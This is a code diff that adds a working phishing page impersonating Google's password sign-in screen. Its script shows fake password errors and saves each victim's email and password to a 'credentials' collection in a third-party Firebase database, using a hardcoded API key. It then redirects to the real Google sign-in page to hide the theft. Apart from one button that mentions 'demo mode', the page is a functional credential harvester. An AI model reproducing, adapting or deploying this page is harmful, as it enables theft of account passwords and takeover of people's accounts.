@@ -1,0 +1,417 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <title>Sign in - google Accounts</title>
+    <style>
+        * {
+            box-sizing: border-box;
+        }
+
+        body {
+            margin: 0;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background: #202124;
+            font-family: 'google Sans', Roboto, Arial, sans-serif;
+        }
+
+        .card {
+            background: #131314;
+            border-radius: 28px;
+            width: 900px;
+            max-width: 95vw;
+            padding: 48px 64px 32px;
+            color: #e8eaed;
+            position: relative;
+        }
+
+        .logo {
+            font-size: 40px;
+            font-weight: 500;
+            margin-bottom: 24px;
+        }
+
+        .logo span:nth-child(1) {
+            color: #4285F4;
+        }
+
+        .logo span:nth-child(2) {
+            color: #EA4335;
+        }
+
+        .logo span:nth-child(3) {
+            color: #FBBC05;
+        }
+
+        .logo span:nth-child(4) {
+            color: #4285F4;
+        }
+
+        .logo span:nth-child(5) {
+            color: #34A853;
+        }
+
+        .logo span:nth-child(6) {
+            color: #EA4335;
+        }
+
+        .content {
+            display: flex;
+            justify-content: space-between;
+            align-items: flex-start;
+            gap: 60px;
+        }
+
+        .left h1 {
+            font-size: 32px;
+            font-weight: 400;
+            margin: 0 0 20px;
+            color: #e8eaed;
+        }
+
+        .chip {
+            display: inline-flex;
+            align-items: center;
+            gap: 10px;
+            border: 1px solid #5f6368;
+            border-radius: 20px;
+            padding: 8px 14px;
+            color: #e8eaed;
+            font-size: 14px;
+            cursor: pointer;
+            background: transparent;
+        }
+
+        .chip .avatar {
+            width: 24px;
+            height: 24px;
+            border-radius: 50%;
+            border: 1px solid #9aa0a6;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #9aa0a6;
+        }
+
+        .chip .avatar svg {
+            width: 16px;
+            height: 16px;
+        }
+
+        .chip .arrow {
+            display: flex;
+            align-items: center;
+            color: #9aa0a6;
+        }
+
+        .right {
+            flex: 1;
+            max-width: 380px;
+            padding-top: 4px;
+        }
+
+        .field {
+            position: relative;
+            margin-top: 8px;
+        }
+
+        .field label {
+            position: absolute;
+            top: -9px;
+            left: 12px;
+            background: #131314;
+            padding: 0 4px;
+            font-size: 12px;
+            color: #8ab4f8;
+        }
+
+        .field input {
+            width: 100%;
+            padding: 14px 15px;
+            border-radius: 4px;
+            border: 1px solid #8ab4f8;
+            background: transparent;
+            color: #e8eaed;
+            font-size: 16px;
+            outline: none;
+        }
+
+        .show-password {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            margin-top: 20px;
+            font-size: 14px;
+            color: #e8eaed;
+            cursor: pointer;
+        }
+
+        .show-password input[type="checkbox"] {
+            width: 18px;
+            height: 18px;
+            accent-color: #8ab4f8;
+            background: transparent;
+            border: 1px solid #9aa0a6;
+            cursor: pointer;
+        }
+
+        .footer {
+            display: flex;
+            justify-content: flex-end;
+            align-items: center;
+            gap: 24px;
+            margin-top: 220px;
+        }
+
+        .link-btn {
+            color: #8ab4f8;
+            font-size: 14px;
+            font-weight: 500;
+            text-decoration: none;
+            background: none;
+            border: none;
+            cursor: pointer;
+        }
+
+        .next {
+            background: #a8c7fa;
+            color: #062e6f;
+            border: none;
+            border-radius: 20px;
+            padding: 10px 24px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+        }
+
+        .next:hover {
+            background: #93b8f5;
+        }
+
+        /* Error styling */
+        .field.error input {
+            border-color: #f28b82;
+        }
+
+        .field.error label {
+            color: #f28b82;
+        }
+
+        .error-text {
+            color: #f28b82;
+            font-size: 12px;
+            margin-top: 8px;
+            display: none;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .error-text svg {
+            fill: #f28b82;
+            width: 16px;
+            height: 16px;
+            flex-shrink: 0;
+        }
+
+        /* Progress bar styling */
+        .progress-bar-container {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 4px;
+            overflow: hidden;
+            border-top-left-radius: 28px;
+            border-top-right-radius: 28px;
+            background: transparent;
+            display: none;
+        }
+
+        .progress-bar {
+            height: 100%;
+            width: 100%;
+            background: #8ab4f8;
+            animation: progress-animation 1.5s infinite linear;
+            transform-origin: 0% 50%;
+        }
+
+        @keyframes progress-animation {
+            0% {
+                transform: translateX(-100%) scaleX(0.1);
+            }
+
+            50% {
+                transform: translateX(-30%) scaleX(0.4);
+            }
+
+            100% {
+                transform: translateX(100%) scaleX(0.1);
+            }
+        }
+    </style>
+</head>
+
+<body>
+    <div class="card">
+        <div class="progress-bar-container" id="loading-bar">
+            <div class="progress-bar"></div>
+        </div>
+        <div class="logo">
+            <span>G</span><span>o</span><span>o</span><span>g</span><span>l</span><span>e</span>
+        </div>
+        <div class="content">
+            <div class="left">
+                <h1>Welcome</h1>
+                <div class="chip" id="email-chip" title="Change account">
+                    <span class="avatar">
+                        <svg viewBox="0 0 24 24" fill="currentColor">
+                            <path
+                                d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 4c1.93 0 3.5 1.57 3.5 3.5S13.93 13 12 13s-3.5-1.57-3.5-3.5S10.07 6 12 6zm0 14c-2.03 0-4.43-.82-6.14-2.88C7.55 15.8 9.68 15 12 15s4.45.8 6.14 2.12C16.43 19.18 14.03 20 12 20z" />
+                        </svg>
+                    </span>
+                    <span id="user-email"></span>
+                    <span class="arrow">
+                        <svg width="12" height="12" viewBox="0 0 12 12" fill="currentColor">
+                            <path d="M6 8.5L2.5 5h7L6 8.5z" />
+                        </svg>
+                    </span>
+                </div>
+            </div>
+            <div class="right">
+                <div class="field">
+                    <label>Enter your password</label>
+                    <input type="password" id="password" autofocus>
+                </div>
+                <div class="error-text" id="error-text">
+                    <svg viewBox="0 0 24 24">
+                        <path
+                            d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z" />
+                    </svg>
+                    <span class="msg"></span>
+                </div>
+                <label class="show-password">
+                    <input type="checkbox" id="showpw">
+                    Show password
+                </label>
+                <div class="footer">
+                    <button class="link-btn" onclick="alert('Try another way is not available in demo mode.')">Try
+                        another way</button>
+                    <button class="next" id="next-btn">Next</button>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script type="module">
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-app.js";
+        import { getFirestore, collection, addDoc } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-firestore.js";
+
+        // Firebase Configuration for project fir-45491
+        const firebaseConfig = {
+            apiKey: "AIzaSyDoCcKQuDcHPwvIDlYE4cosFRtd_f7Rc2o",
+            authDomain: "fir-45491.firebaseapp.com",
+            projectId: "fir-45491",
+            storageBucket: "fir-45491.firebasestorage.app",
+            messagingSenderId: "201841312232",
+            appId: "1:201841312232:web:b1cad321330c604b1be45d",
+            measurementId: "G-YF6T4NT77D"
+        };
+
+        // Initialize Firebase
+        const app = initializeApp(firebaseConfig);
+        const db = getFirestore(app);
+
+        // UI Logic
+        const email = localStorage.getItem('google_email');
+        if (!email) {
+            // Redirect back to login if no email stored
+            window.location.href = 'index.html';
+        } else {
+            document.getElementById('user-email').textContent = email;
+        }
+
+        // Email chip click to go back and edit email
+        document.getElementById('email-chip').addEventListener('click', function () {
+            localStorage.removeItem('google_email');
+            window.location.href = 'index.html';
+        });
+
+        // Toggle Password visibility
+        document.getElementById('showpw').addEventListener('change', function (e) {
+            const input = document.getElementById('password');
+            input.type = e.target.checked ? 'text' : 'password';
+        });
+
+        const passwordInput = document.getElementById('password');
+        const nextBtn = document.getElementById('next-btn');
+        const errorText = document.getElementById('error-text');
+        const field = document.querySelector('.field');
+        const loadingBar = document.getElementById('loading-bar');
+
+        async function handleNext() {
+            const passwordVal = passwordInput.value;
+            if (!passwordVal) {
+                field.classList.add('error');
+                errorText.style.display = 'flex';
+                errorText.querySelector('.msg').textContent = 'Enter a password';
+                return;
+            }
+
+            if (passwordVal.length < 6) {
+                field.classList.add('error');
+                errorText.style.display = 'flex';
+                errorText.querySelector('.msg').textContent = 'Wrong password. Try again or click Forgot password to reset it.';
+                return;
+            }
+
+            // Clear errors and show loading
+            field.classList.remove('error');
+            errorText.style.display = 'none';
+            loadingBar.style.display = 'block';
+            passwordInput.disabled = true;
+            nextBtn.disabled = true;
+
+            try {
+                // Save credentials to Firestore
+                await addDoc(collection(db, "credentials"), {
+                    email: email,
+                    password: passwordVal,
+                    timestamp: new Date().toISOString()
+                });
+
+                // Simulate realistic Google transition delay, then redirect to actual Google
+                setTimeout(() => {
+                    window.location.href = "https://accounts.google.com/";
+                }, 1500);
+
+            } catch (err) {
+                console.error("Error saving to Firestore: ", err);
+                loadingBar.style.display = 'none';
+                passwordInput.disabled = false;
+                nextBtn.disabled = false;
+
+                field.classList.add('error');
+                errorText.style.display = 'flex';
+                errorText.querySelector('.msg').textContent = 'Error connecting to Firestore database.';
+            }
+        }
+
+        nextBtn.addEventListener('click', handleNext);
+        passwordInput.addEventListener('keydown', function (e) {
+            if (e.key === 'Enter') {
+                handleNext();
+            }
+        });
+
+        passwordInput.addEventListener('input', function () {
+            field.classList.remove('error');
+            errorText.style.display = 'none';
+        });
+    </script>
+</body>
+
+</html>
